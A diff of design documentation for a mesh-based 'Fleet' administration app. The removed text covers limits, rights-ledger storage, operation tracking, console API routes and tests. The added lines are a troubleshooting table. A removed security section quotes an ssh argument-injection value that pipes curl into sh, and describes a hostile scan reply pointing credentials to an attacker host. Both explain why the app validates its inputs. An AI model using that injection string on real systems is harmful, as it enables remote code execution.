-| `MAX_SUBNETS` / `MAX_NET_ADDRESSES` | 16 networks scanned / 4096 addresses per network before narrowing |
-| `MAX_TRANSFER` | 32 MiB per file, either way |
-| `READ_SLICE` / `WRITE_SLICE` | 32 KiB down / 24 KiB up per frame (a write also carries the signature that authorises it) |
-| `MAX_ENTRIES` | 500 rows per listing, with the rest counted |
-| `MAX_FILE_CALLS` | 8 file operations hosted at once, per peer |
-| `MAX_UPLOADS` / `UPLOAD_IDLE` | 2 uploads per operator / reaped after 300 s |
-| `MAX_GRANT_SESSIONS` | 4 passwordless console sessions per operator |
-| `MAX_DOCKER_CALLS` / `MAX_DOCKER_SLOW` | 4 docker operations hosted at once per peer, of which 2 slow ones (pulls, updates, checks, deploys) |
-| `MAX_CHECKS` / `CHECK_CONCURRENCY` | 40 image references asked of registries per check, 6 at a time |
-| `SETTLE` | 5 s a recreated container must stay up, or the old one is put back |
-| `MAX_ARCHIVE` | 2 MiB, 64 members read out of a container (a Portainer stack's directory) |
-| `MAX_UPDATE_STACKS` | 32 stacks one node's *Update* may also bring up |
-| `MAX_GROUPS` / `MAX_GROUP_NODES` | 32 groups / 512 nodes in one |
-| `MAX_RESPONSE` (docker) | 4 MB read from one Engine API answer |
-| `MAX_COMPOSE` | 40,000 B, so one reply frame still fits |
-| `_STACK_OUTPUT_LINES` | 200 lines of a stack's own output forwarded per update |
+| The request stays *Waiting for its answer* | Fleet must be on over there, and a person must answer it. Check the id |
+| *No answer* | The machine is off, out of reach, or slow. **Retry** |
+| "It sends nothing: …" in Logs | Give the Fleet app of that machine the permission to read its log |
+| The update is refused | On that machine, run `./install.sh --allow-update`; see [`../../FAQ.md`](../../FAQ.md) |
+| Docker is missing from a machine | Its node cannot reach the Docker socket: `./install.sh --docker` there, with what that grants in mind |
+| The SSH key changed | Find out why before you accept it: a reinstalled machine, or another one answering at that address |
+| The administrator password is refused | The run stops at once rather than using up attempts. Correct it and start again |
 
-A reply that will not fit one frame is **cut**, never sent whole and dropped:
-`_dump_json` drops whole entries from the named list keys, and cuts a named text
-key from the front — a log is read from its end, and no fixed ceiling on it
-would do, because under JSON escaping one `ESC` becomes six characters and a
-screen of colour codes is six times its own length on the wire.
-
-**Two ceilings on signed requests, chosen from the ledger.** Every signed frame
-costs an ML-DSA verification before a handler sees it, and node ids are free to
-mint, so a stranger is held to 64 per 10 s. That number was also applied to
-operators, and an operator doing nothing but their job crossed it: a console
-driving this node asks one frame per read and polls for changes, and a file goes
-over in 24 KiB slices, so a few megabytes are a hundred frames in a few seconds.
-Every spent window was reported to the node as a flood — four of them and the
-node being managed held its own operator *suspect*, dropped their traffic and
-let their links go. "My remote console keeps dropping" and "my links are
-unstable" were that. A node this one granted anything is now counted against
-`MAX_OPERATOR_REQUESTS` instead: still a ceiling, still reported, sized for a
-transfer at full speed. Which ceiling applies is read from **our ledger**, keyed
-by the end-to-end session's identity — never from the frame — so a stranger
-cannot claim it, and revoking a grant makes that node a stranger again at once.
-
-The ledger **fails closed**: what cannot be read grants nothing (we forget who we
-believed, rather than trusting a forged list), and an unknown capability name is
-dropped at load — a doctored file cannot slip a capability through.
-
-### How the ledger is stored
-
-In the app's encrypted drawer, **one entry per row**: `operator:<id>`,
-`managed:<id>`, `pending:<id>`, `asked:<id>`, `provisioned:<digest>`,
-`sshkey-info:<id>`, `group:<name>`. A change writes the rows that changed. Two more
-documents sit beside them, which an older version leaves alone: `fleet-notices`
-(endings still to be said) and `fleet-passwords`.
-
-- **Full means refused.** The drawer holds 8 MiB, and a relation weighs about
-  7 KiB (its signed proof), so it fills near a thousand of them, well before
-  `MAX_MANAGED`. A relation that does not fit is not made: `add_operator` and
-  `add_managed` return `None`, and `FleetState.refusal` says why. Nothing is ever
-  accepted in memory and forgotten at the next start.
-- **Strangers come last.** Requests waiting for a human are capped at
-  `MAX_PENDING_IN`, and their stored copies are the first thing erased when
-  anything else needs the room. A trusted operator asking for one more right
-  takes a stranger's place in a full queue. A request repeated unchanged is not
-  written again.
-- **A damaged entry costs itself.** It is ignored, named on stderr and in
-  `FleetState.problems()`, and the rest of the ledger loads. A drawer that cannot
-  be read at all grants nothing and is not written at load.
-- **Last reports are a cache.** `fleet-status` keeps them, written at most once a
-  minute: they are asked for again within seconds, and each write rewrites the
-  drawer.
-
-**Older versions.** They kept the whole ledger in one document, `fleet-state`, and
-cut it at 200 KiB — in the middle of a row, so that the next start read nothing.
-At the first start on this version the document is split into entries; one already
-cut gives back every row before the cut (operators come first in it).
-
-`fleet-state` is still written, for a node put back on an older version: the
-settings (they live only there), then keys, operators, managed nodes, groups and
-the rest while they fit in 120 KiB, without the signed proofs — which that version
-keeps but never checks. The margin is what lets it add rows without reaching its
-own cut. Rows left out are named in `fleet-left-out`, and requests from strangers
-are never copied. The document carries `format: 2`; an older version writes it
-back without, which is how this one knows that it was in charge meanwhile. What it
-then no longer lists, it **took away**: a right revoked there stays revoked here,
-proofs are put back from the entries, and only the rows it was never shown are
-kept as they were.
-
-## Tracking operations
-
-An action sent to a remote node answers **asynchronously**: the HTTP request
-returns at once, the answer arrives later over the mesh. The console bridge
-therefore keeps a register of operations (`jobs` in the snapshot): `rid`, type,
-the node targeted, state (`running` / `ok` / `failed`), a `detail` (a sentence) and a `why` (a word:
-`no_answer`, or the code the machine refused with). An installation also keeps
-`results`, one row for each machine with its `code` and the `keys` to compare. The
-deployment and scan panels follow their own instead of staying frozen on "in
-progress", and a request the console refuses outright is shown as refused, with
-the reason — never as running.
-
-The interface presents them in the **notification centre** — the bell in the top
-bar, with an unread counter. Pending access requests are there too: those are
-the two things that need somebody's attention. An item is "unread" by its `rid`
-**and** its state, so an operation finishing is news even if its start already
-was; opening the menu marks what is shown. Clicking a row goes to the section
-concerned.
-
-> These items used to be badges placed directly in the top bar, which **grew**
-> with every operation — the one place on the page whose height must not move.
-> The list is bounded (`NOTIF_MAX`), and so is the set of read keys
-> (`NOTIF_SEEN_MAX`).
-
-A machine that never answered (`failed`, with `why` `no_answer`) is neither a success nor a refusal: its
-card says "no answer" for that act, with **Retry**, until the same act gets an
-answer.
-
-Two properties not to break:
-
-- **Closing does not depend on ordering.** A nearby peer can answer in under a
-  millisecond, before the calling thread has noted the `rid`. A closure that
-  arrives too early is set aside and applied to the record, or the operation
-  would stay "in progress" forever.
-- **Everything is bounded** (`MAX_JOBS`), including the table of early closures.
-  Finished operations give way first (`DONE_JOBS`, 64, are kept): a running one is
-  never dropped from the list to make room for them.
-
-### Every operation ends
-
-What we asked is kept in one book (`fleet_requests.RequestBook`): the `rid`, the
-machine, the kind, and how long that kind may stay silent. Past it the operation
-ends as **no answer** (`why: "no_answer"`), instead of "in progress" for ever.
-
-| Kind | Silence allowed |
-|---|---|
-| status, links, logs, opening a shell | 45 s |
-| invitation | 90 s: its address is checked from elsewhere first |
-| notice | 60 s |
-| docker | 150 s, or 70 min for a slow operation |
-| scan | 8 min |
-| update | 2 min for the first word, then 62 min |
-| provisioning | 4 min for the first word (an invitation is made first), then 32 min |
-
-"No answer" is not "it did not happen". An answer that arrives in the following 10
-minutes (`LATE`) is still accepted and corrects the row. The book holds 1024
-questions; when it is full the cheap ones (a status, a log read) give way first
-and say so, so polling many machines cannot make an update's result unrecognised.
-
-## Reply size
-
-A reply must fit in **one DATA frame**. Cutting JSON at a byte offset produces
-something the recipient cannot parse and silently drops — the worst possible
-failure for a reply an operator is waiting on. Replies are therefore trimmed by
-**removing entries**, never bytes: `_dump_json(document, *lists_to_shrink)`
-shortens the named lists until the frame fits, and `truncated` says how many
-went. The interface reports it ("N result(s) dropped… narrow the target"). If
-there is nothing left to remove, a readable error goes out instead of an
-unreadable frame.
-
-## Console API
-
-All behind the console session (Bearer or cookie). Details:
-[`Docs/WebConsole/guide`](../WebConsole/guide).
-
-Every `POST /api/fleet/*` answer carries `ok`, and a false one always carries a
-sentence in `error` beside its 4xx/5xx status: a rights list that was refused, a
-request that is no longer waiting, a deployment with no right chosen. An action
-that travels answers `ok` with a `rid` once it is **sent**; what the far node
-says about it arrives in `jobs` (see "Tracking operations").
-
-**A refusal may carry a `code`** beside its sentence: `stack_exists`,
-`file_exists`, `host_key_changed`, `bad_port`… The machine that refused puts it in
-its `ERROR` frame, and it is kept to the page, which acts on it and says it in the
-reader's language. A code is a lowercase word of at most 48 letters and digits or it is
-dropped (`fleet_report.clean_code`); `no_answer` is this node's own and is never
-taken from a machine. Why an invitation could not be made travels as `why` instead,
-the name version 0.5.0 reads, with the same limits. An older one sends none, and the sentence is then all there
-is. Input past `SHELL_PASTE_MAX` answers 413, `input_too_long`: nothing was sent.
-
-| Method | Route | Role |
-|---|---|---|
-| GET | `/api/fleet/state?since=` | snapshot (nodes, notifications, log, capabilities, facts, **jobs**, scans) |
-| GET | `/api/fleet/shell?sid=&offset=[&wait=1]` | terminal bytes (base64); `wait=1` holds the answer until there are some |
-| POST | `/api/fleet/docker` | `{node, op, …}` → one docker operation. The reads are waited on; the slow ones (pulls, updates, checks, deploys) hand back a `rid`, and `{node, op: "answer", rid}` returns their answer once it is in, `{pending: true}` until then |
-| POST | `/api/fleet/stacks` | `{node, stacks[]}` → which stacks *Update* also brings up there |
-| POST | `/api/fleet/groups` | `{op:"set", group, nodes, create?}`, `{op:"rename", group, to}`, `{op:"remove", group}`, `{op:"node", node, groups}` → groups, local to this console |
-| POST | `/api/fleet/update-group` | `{group}` → *Update* on every node in it: `{ok, started, refused, why, error?}` |
-| GET | `/api/fleet/keys` | local SSH keys — **metadata only** |
-| POST | `/api/fleet/enrol` / `approve` / `deny` / `revoke` | enrolment |
-| POST | `/api/fleet/caps-set` | an operator's rights **on this node** (a local human) |
-| POST | `/api/fleet/caps-request` / `caps-drop` | ask for / hand back a right on a managed node |
-| GET | `/api/remote/targets` | nodes that granted `manage`, and whether **this** login holds a session on each: another browser's is never shown as ours |
-| POST | `/api/remote/connect` / `disconnect` | opens / closes a session on a managed node's console. `{node, password}`, or `{node}` alone when that node granted `passwordless` |
-| *(any console route)* | the `X-NMesh-Node: <id>` header | relays the call to that node instead of running it here — for a control frame, the same frame goes down the relay and that node's plane decides |
-| POST | `/api/fleet/status` / `update` / `scan` | actions |
-| POST | `/api/fleet/invite` | `{node, form}` (`short` or `long`) → `{form, text, expires_at}`, with a QR code when the text fits one. The one fleet route that **waits** for its answer: what comes back lets one machine in, and the page shows it once |
-| POST | `/api/fleet/password` | `{node}` → `{node, host, label, at, password}`, the console password a machine provisioned from here sent with its claim. Readable again for 10 minutes after the first time (`forget_at`), then 404. The snapshot's `passwords` lists who has one waiting, never the password |
-| POST | `/api/fleet/shell` / `input` / `resize` / `close` | the shell |
-| GET | `/api/fleet/shell?node=` | the live session on that node — what a page re-attaching to a shell it did not open asks |
-| GET | `/api/fleet/shell?rid=[&wait=1]` | the shell *this* request opened, or `409 {error, failed: true}` once the far node refused it |
-| GET | `/api/fleet/files?node=&path=` | one directory, as rows |
-| GET | `/api/fleet/file?node=&path=` | one file, as an attachment |
-| POST | `/api/fleet/mkdir` | `{node, path, name}` |
-| POST | `/api/fleet/upload` | `{node, path, name, data, overwrite?}` — base64, capped at 46 MiB on the wire for 32 MiB of file |
-| POST | `/api/fleet/provision` | deployment |
-| POST | `/api/apps/enable` / `disable` / `install` / `uninstall` | built-in apps |
-
-## Tests
-
-- [`tests/test_fleet.py`](../../tests/test_fleet.py) — the three gates, in
-  isolation: an unsigned command, an altered body, a replayed signature, a
-  signature for another node or another `purpose`, an unenrolled sender, a
-  missing capability, an unsolicited reply, a shell addressed by a third party,
-  fuzzing, and the change of rights: asking grants nothing, `ENROL_NARROW` can
-  only take away, losing `shell` closes the shell already open; and the console
-  relay: refused paths, splitting/reassembly, an over-large reply explained and
-  not truncated, a reply forged by a third party ignored, concurrent calls
-  bounded; `passwordless`: the grant mints a session, either capability
-  missing mints nothing, taking one back ends the sessions already open, and the
-  count held per operator is bounded; and the files: refused without `shell`,
-  slices in and out, an upload that lands only when it is whole, and transfers
-  dropped when the right goes.
-- [`tests/test_fleet_endings.py`](../../tests/test_fleet_endings.py) — operations
-  that end without an answer, endings said again to a machine that was off, late and
-  misaddressed answers, adoption that cannot widen, and one operator among several.
-- [`tests/test_fleet_shell.py`](../../tests/test_fleet_shell.py) — real ptys: a
-  large paste, a program that does not read, last words and exit status, shells
-  attended and not.
-- [`tests/test_fleet_bridge.py`](../../tests/test_fleet_bridge.py) — what the console
-  is told: remote sessions per login, jobs, groups, passwords, levels, uploads.
-- [`tests/test_fleet_outbox.py`](../../tests/test_fleet_outbox.py) — a link held
-  shut: an update's end still arrives, output that gave way is counted, a full
-  node refuses in words, and no slot stays taken.
-- [`tests/test_fleet_report.py`](../../tests/test_fleet_report.py) — a status, a
-  scan and a docker answer with the wrong thing in every field, over the wire and
-  already saved; the `fleet_report` fuzz target aims at the same parsers.
-- [`tests/test_fleet_state.py`](../../tests/test_fleet_state.py) — the ledger
-  (failing closed, bounds, `narrow_only` that can only take away), its storage
-  against the real drawer (a fleet past the old 200 KiB, a full drawer, a damaged
-  entry, the way to and from an older version) and machine facts.
-- [`tests/test_fleet_files.py`](../../tests/test_fleet_files.py) — the file
-  surface on its own: a path that is not a path, a name carrying a separator, a
-  fifo pretending to be a file, a listing that is bounded and says so, and an
-  upload that leaves nothing behind when it is interrupted.
-- [`tests/test_fleet_provision.py`](../../tests/test_fleet_provision.py) — the
-  secret leaks nowhere, and the bootstrap is not an injection surface.
-- [`tests/test_fleet_install.py`](../../tests/test_fleet_install.py) — an install
-  from end to end against an `ssh`, a `su` and a `sudo` that ask like the real
-  ones: one elevation, `set -eu` in force, a wrong password said at once, nothing
-  sent to a machine nobody confirmed, a passphrase typed only to `ssh-add`.
-- [`tests/test_fleet_docker.py`](../../tests/test_fleet_docker.py) — the Engine
-  client against a socket that answers like a daemon (both framings, an error
-  inside a 200, an oversized answer, an engine that dropped our API version, an
-  archive carrying a link or a climbing name) and Portainer's client (the
-  environment handed back on a redeploy, stored git credentials kept, a probe
-  that sends no token, HTTP only to loopback).
-- [`tests/test_fleet_stacks.py`](../../tests/test_fleet_stacks.py) — stacks from
-  labels (a Portainer stack known by its directory), the update each stack gets,
-  the replacement of a container (what the old image supplied left out,
-  anonymous volumes and aliases kept, the old one put back when the new one does
-  not stay up), the states a check tells apart, and the compose argv.
-- [`tests/test_console_fleet.py`](../../tests/test_console_fleet.py) — routes and
-  app toggles.
-- [`tests/test_fleet_codes.py`](../../tests/test_fleet_codes.py) — a refusal's code
-  from the machine to the page, ports, what a replacement needs said, one sign-in's
-  sessions, and the relay handing a far refusal on untouched.
-- [`tests/test_fleet_page.py`](../../tests/test_fleet_page.py) with
-  [`tests/fleet_page_test.js`](../../tests/fleet_page_test.js) — the page and the
-  terminal in a real browser, against a console answered from the test: refusals,
-  answers held back until another machine is on screen, markup in every field,
-  malformed machines, keys and files that must not reach the wrong one. Needs
-  `node` with Playwright and Chromium; skipped without them.
-- [`tests/integration/test_fleet.py`](../../tests/integration/test_fleet.py) —
-  two real nodes, a real mesh.
-
-
-## Argv is not a shell, and that is the point
-
-Nothing the fleet app runs goes through a shell: every subprocess is
-`create_subprocess_exec` with an argv list, so there is no quoting to get wrong.
-What there *is* to get wrong is which argv element a value lands in.
-
-OpenSSH reads a leading `-` as an option, and `-o` takes its argument attached.
-A username pasted into `f"{user}@{host}"` therefore decided what ssh did:
-`-oProxyCommand=curl${IFS}x|sh#` has no whitespace, is under 64 characters, and
-ran through `/bin/sh`. So:
-
-- a username and a `sudo_user` must match `_ACCOUNT_RE` — a real account name;
-- a `key_path` must be absolute and must not start with `-` (`-i` takes a
-  separate element, so a dash there is an option of its own);
-- the destination is passed as `-l user host`, never glued, so no argv element
-  begins with a character the caller chose.
-
-The same rule applies to the **target address**. `ip` decides where a credential
-is offered, and it arrives from a managed node's LAN scan — a hostile one could
-answer `collector.attacker.example` under a label reading `192.168.1.42`, and
-the password typed for that deploy would go to whatever answered. It is
-validated as a literal address where the reply arrives *and* where the target is
-used; the label is shown beside the address, never instead of it.
+Turning Fleet off (**Apps**) stops it and keeps its state. **Uninstalling it
+erases its encrypted storage**: rights, proofs, imported keys and history.
